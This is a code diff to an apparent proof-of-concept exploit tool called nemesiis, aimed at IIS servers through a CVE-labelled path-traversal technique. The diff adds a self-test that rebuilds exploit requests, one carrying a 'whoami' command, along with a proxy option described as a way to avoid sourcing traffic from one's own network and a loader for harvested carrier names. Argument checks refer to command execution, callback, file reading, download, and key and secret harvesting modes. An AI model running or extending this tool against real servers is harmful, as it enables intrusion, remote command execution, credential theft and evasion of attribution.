@@ -490,11 +490,14 @@ from .carriers import (  # noqa: F401
     PROVENANCE,
     WINSXS_DIRS,
     arch_of,
+    by_family,
+    corpus_stats,
     family_of,
     order_by_arch_stage,
     order_by_priority,
     version_of,
 )
+from .carriers import load as load_carriers
 
 # --------------------------------------------------------------------------- #
 # corpus-coverage awareness (the netfx- generation gap) #
@@ -603,6 +606,84 @@ def coverage_for_iis(iis_token):
                 "held": bool(matching), "held_versions": sorted(matching),
                 "gap_note": gap_note, "caveat": caveat}
     return None
+
+
+def run_selftest(args=None):
+    """Verify this installation offline: data parses, requests build, and the
+    bytes match the digests frozen at release.
+
+    Answers the question someone has after `pip install` -- "is this working?" --
+    without pointing it at a host. Also catches a corrupted or partially-installed
+    data file, and a corpus edited in a way that changed request construction.
+    Contacts nothing.
+    """
+    problems = []
+    print("SELFTEST nemesiis %s" % _PKG_VERSION)
+
+    carriers_n = len(WINSXS_DIRS)
+    print("  data file      : %d carriers, %d netfx- / %d netfx4-"
+          % (carriers_n, len(by_family("netfx")), len(by_family("netfx4"))))
+    if carriers_n == 0:
+        problems.append("carrier data file is empty")
+
+    fixture = os.path.join(os.path.dirname(os.path.abspath(__file__)),
+                           "data", "golden_requests.json")
+    if not os.path.exists(fixture):
+        problems.append("golden fixture missing: %s" % fixture)
+    else:
+        import hashlib as _hl
+        import json as _json
+        data = _json.load(open(fixture, encoding="utf-8"))
+        consts = {"marker": {}, "cmd": {"cmd": "whoami"}, "compact": {"compact": True},
+                  "header-cmd": {"header_cmd": True}, "proc": {"proc": True}}
+        checked = bad = 0
+        for case in data["cases"]:
+            kind = case[0]
+            try:
+                if kind == "enc":
+                    _, car, brk, trv, bsl, want = case
+                    apply_encodings(brk, trv, bsl)
+                    try:
+                        req = build_request("https://example.invalid",
+                                            path_universal(car, build_body("a1b2c3d4"),
+                                                           "UniqXy", dots=8, pad=42))[3]
+                    finally:
+                        apply_encodings("raw", "raw", "raw")
+                elif kind == "depth":
+                    _, car, dots, pad, want = case
+                    req = build_request("https://example.invalid",
+                                        path_universal(car, build_body("a1b2c3d4"),
+                                                       "UniqXy", dots=dots, pad=pad))[3]
+                elif kind == "body":
+                    _, car, name, want = case
+                    req = build_request("https://example.invalid",
+                                        path_universal(car, build_body("a1b2c3d4",
+                                                                       **consts[name]),
+                                                       "UniqXy"))[3]
+                else:
+                    continue
+            except Exception as error:
+                problems.append("%s case failed to build: %s" % (kind, error))
+                bad += 1
+                continue
+            got = _hl.sha256(re.sub(r"[0-9a-f]{8}", "NONCE",
+                                    req.decode("latin1")).encode()).hexdigest()
+            checked += 1
+            if got != want:
+                bad += 1
+        print("  request digests: %d checked, %d mismatched" % (checked, bad))
+        if bad:
+            problems.append("%d request digest(s) do not match the release -- "
+                            "the exploit bytes have changed" % bad)
+
+    print("  python         : %s" % sys.version.split()[0])
+    if problems:
+        for p_ in problems:
+            print("  FAIL: " + p_)
+        print("SELFTEST-VERDICT problems=%d" % len(problems))
+        return 1
+    print("SELFTEST-VERDICT ok=1 note=installation healthy; no network was contacted")
+    return 0
 
 
 def run_coverage(args=None):
@@ -1343,13 +1424,24 @@ def _sidestep_frame(nonce, statements):
     ]
 
 
+PROXY = None          # (host, port) when --proxy is given; None = direct
+
+
 def build_request(target, path, extra_headers=None, host_header=None):
     parts = urlsplit(target)
     if parts.scheme not in ("http", "https") or not parts.hostname:
         raise SystemExit("target must be an http(s) URL")
     tls = parts.scheme == "https"
+    # Through a proxy, a plain-HTTP request carries the absolute URI; an HTTPS one
+    # still carries the relative path, because the tunnel is opened with CONNECT
+    # before the request is sent. Only proxying changes these bytes -- the default
+    # path is untouched, which is what keeps the frozen digests valid.
+    if PROXY and not tls:
+        request_target = "%s://%s%s" % (parts.scheme, host_header or parts.netloc, path)
+    else:
+        request_target = path
     lines = [
-        "GET " + path + " HTTP/1.1",
+        "GET " + request_target + " HTTP/1.1",
         "Host: " + (host_header or parts.netloc),
         "User-Agent: nemesiis-cve-2026-142748-poc",
         "Accept: */*",
@@ -1377,22 +1469,37 @@ class DryRunBlocked(Exception):
     machine. The entry point catches this and reports what *would* have been sent.
     """
 
-    def __init__(self, host, port, request):
+    def __init__(self, host, port, request, via=None):
         self.host = host
         self.port = port
         self.request = request
-        super().__init__("dry-run: connection to %s:%s suppressed" % (host, port))
+        self.via = via
+        where = "via proxy %s:%s" % via if via else "to %s:%s" % (host, port)
+        super().__init__("connection %s suppressed" % where)
 
 
 def send(host, port, tls, request, timeout, insecure, connect_timeout=None):
     if DRY_RUN:
-        raise DryRunBlocked(host, port, request)
+        raise DryRunBlocked(host, port, request, via=PROXY)
     _stat_inc("requests_sent") # --stats: one wire request (retries count)
     if connect_timeout is None:
         connect_timeout = min(timeout, 8.0)
-    sock = socket.create_connection((host, port), timeout=connect_timeout)
+    sock = socket.create_connection(PROXY or (host, port), timeout=connect_timeout)
     try:
         if tls:
+            if PROXY:                      # establish the tunnel before the handshake
+                sock.sendall(("CONNECT %s:%d HTTP/1.1\r\nHost: %s:%d\r\n\r\n"
+                              % (host, port, host, port)).encode("latin-1"))
+                buf = b""
+                while b"\r\n\r\n" not in buf:
+                    chunk = sock.recv(4096)
+                    if not chunk:
+                        break
+                    buf += chunk
+                status = buf.split(b"\r\n", 1)[0]
+                if b" 200" not in status:
+                    raise OSError("proxy refused CONNECT: %s"
+                                  % status.decode("latin-1", "replace")[:90])
             context = ssl.create_default_context()
             if insecure:
                 context.check_hostname = False
@@ -3128,6 +3235,17 @@ def main():
                              "class + ONE redacted context line; passwords redacted); "
                              "all = both. --json for a machine-readable form; exit 1 "
                              "when any finding rows")
+    parser.add_argument("--proxy", metavar="HOST:PORT",
+                        help="route requests through an HTTP proxy (CONNECT for https, "
+                             "absolute-URI for http) -- for interception or for not "
+                             "sourcing traffic from your own egress")
+    parser.add_argument("--selftest", action="store_true",
+                        help="verify this installation offline (data file + request "
+                             "digests); contacts nothing, needs no target")
+    parser.add_argument("--winsxs-file", metavar="PATH",
+                        help="read carrier names from PATH instead of the bundled "
+                             "data file -- for trying names harvested with "
+                             "--contrib-carriers without editing the package")
     parser.add_argument("--contrib-carriers", action="store_true",
                         help="enumerate the aspnet_webadmin carrier components present on "
                              "a host you can already read, and print a ready-to-paste "
@@ -3236,6 +3354,27 @@ def main():
     # for every code path before any dispatch happens.
     global DRY_RUN
     DRY_RUN = bool(getattr(args, "dry_run", False))
+
+    # --winsxs-file: swap the corpus for one the operator supplied. Rebinding the
+    # module globals is what target_names() and the ordering helpers read.
+    if getattr(args, "proxy", None):
+        global PROXY
+        if ":" not in args.proxy:
+            parser.error("--proxy expects HOST:PORT")
+        ph, _, pp = args.proxy.rpartition(":")
+        try:
+            PROXY = (ph, int(pp))
+        except ValueError:
+            parser.error("--proxy port must be numeric")
+
+    if getattr(args, "winsxs_file", None):
+        global WINSXS_DIRS, PROVENANCE
+        try:
+            WINSXS_DIRS, PROVENANCE, _ = load_carriers(args.winsxs_file)
+        except (OSError, ValueError) as error:
+            parser.error("--winsxs-file: %s" % error)
+        print("note: corpus overridden from %s (%d carriers)"
+              % (args.winsxs_file, len(WINSXS_DIRS)))
 
     if args.triage and args.exhaustive:
         parser.error("--triage and --exhaustive are alternative depth stages "
@@ -3362,6 +3501,15 @@ def main():
             parser.error("--coverage is a standalone offline mode: it contacts "
                          "nothing (combine it with nothing but --iis-version)")
         sys.exit(run_coverage(args))
+    if args.selftest:
+        if (args.target or args.fleet or args.check or args.cmd or args.callback or args.read
+                or args.native or args.download or args.disclose or args.simple
+                or args.target_rel or args.exec_cmd or args.exec_split_cmd or args.patch_check
+                or args.sidestep or args.contrib_carriers
+                or args.harvest in ("keys", "secrets", "all")):
+            parser.error("--selftest is an offline mode: it contacts nothing "
+                         "(combine it with nothing)")
+        sys.exit(run_selftest(args))
     if args.fleet:
         if (args.cmd or args.exec_cmd or args.exec_split_cmd or args.patch_check or args.read
                 or args.simple or args.native or args.download or args.disclose or args.sidestep
@@ -3556,6 +3704,5 @@ if __name__ == "__main__":
     try:
         main()
     except DryRunBlocked as blocked:
-        print("DRY-RUN: connection to %s:%s suppressed -- no socket was opened"
-              % (blocked.host, blocked.port))
+        print("DRY-RUN: %s -- no socket was opened" % blocked)
         print("DRY-RUN: would have sent %d bytes" % len(blocked.request))
